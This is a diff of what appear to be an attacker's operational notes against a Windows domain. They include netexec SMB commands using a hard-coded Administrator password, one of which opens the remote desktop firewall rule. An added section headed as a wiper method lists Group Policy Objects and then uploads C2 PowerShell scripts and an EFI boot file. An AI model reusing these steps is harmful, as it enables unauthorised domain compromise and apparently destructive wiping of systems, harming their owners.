@@ -179,7 +179,16 @@ netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia
 netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia.test -x 'netsh advfirewall firewall set rule group="remote desktop" new enable=Yes'
 
 
+
 NEW WHIPER METHOD:
+
+FIND GPOs: 
+Import-Module GroupPolicy
+
+Get-GPO -All |
+    Select-Object DisplayName, Id, GpoStatus, CreationTime, ModificationTime |
+    Format-Table -AutoSize
+
 upload C2-app/PS1-er/GPOFix.ps1 
 upload C2-app/PS1-er/EFI/ItsOverBuddy.ps1 
 upload C2-app/PS1-er/EFI/boot_hello_text.efi
